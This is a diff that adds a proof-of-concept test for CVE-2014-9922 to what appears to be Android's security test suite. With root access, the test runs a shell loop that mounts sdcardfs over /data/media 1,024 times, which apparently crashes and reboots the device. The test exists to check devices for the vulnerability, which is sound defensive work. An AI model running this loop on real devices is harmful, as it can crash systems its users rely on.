@@ -163,4 +163,18 @@ public class Poc17_04 extends SecurityTestCase {
               Thread.sleep(60000);
           }
       }
+
+    /**
+     *  b/32761463
+     */
+    public void testPocCVE_2014_9922() throws Exception {
+      enableAdbRoot(getDevice());
+      AdbUtils.runCommandLine(
+          "for i in `seq 1024`; do mount -t sdcardfs /data/media /data/media; done",
+          getDevice());
+      AdbUtils.runCommandLine("mount", getDevice());
+      // STS begins the next test before device finishes rebooting,
+      // sleep to allow time for device to reboot.
+      Thread.sleep(60000);
+    }
  }
